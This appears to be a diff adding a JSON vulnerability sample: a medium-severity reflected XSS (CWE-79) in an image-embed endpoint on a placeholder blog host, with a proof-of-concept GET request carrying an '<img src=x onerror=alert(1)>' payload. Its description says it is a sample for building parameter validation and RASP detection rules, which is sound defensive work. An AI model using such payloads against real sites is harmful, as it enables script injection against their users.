@@ -1,0 +1,19 @@
+{
+  "vuln_id": "VULN-2026-0056",
+  "vuln_type": "xss",
+  "cwe": "CWE-79",
+  "title": "图片外链接口 onerror 事件 XSS",
+  "severity": "medium",
+  "target": {"scheme": "https", "host": "blog.example.com", "port": 443},
+  "poc": {
+    "method": "GET",
+    "uri": "https://blog.example.com/img/embed?img=%3Cimg%20src%3Dx%20onerror%3Dalert%281%29%3E",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Referer": "https://blog.example.com/"
+    },
+    "query": {"img": "<img src=x onerror=alert(1)>"},
+    "client_ip": "203.0.113.122"
+  },
+  "description": "边界样本：onerror 事件载荷，生成参数校验与 RASP 检测规则"
+}
